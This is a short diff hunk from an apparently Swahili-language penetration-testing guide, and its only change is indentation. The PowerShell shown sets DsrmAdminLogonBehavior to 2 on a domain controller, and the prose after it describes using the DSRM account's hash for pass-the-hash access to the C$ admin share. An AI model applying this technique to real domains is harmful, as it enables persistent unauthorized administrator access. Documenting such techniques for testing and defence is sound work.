@@ -16,9 +16,9 @@ $lsaPath = 'HKLM:\SYSTEM\CurrentControlSet\Control\Lsa'
 $current = Get-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -ErrorAction SilentlyContinue
 
 if ($null -eq $current) {
-New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
+    New-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2 -PropertyType DWORD
 } else {
-Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
+    Set-ItemProperty -Path $lsaPath -Name DsrmAdminLogonBehavior -Value 2
 }
 ```
 Hash iliyopatikana inaweza kutumika katika session ya pass-the-hash kufikia resources kama vile share ya kiutawala `C$`. Kwa akaunti hii ya ndani, tumia jina la computer la domain controller kama thamani ya `/domain`:<sup>[[3]](#references)</sup>
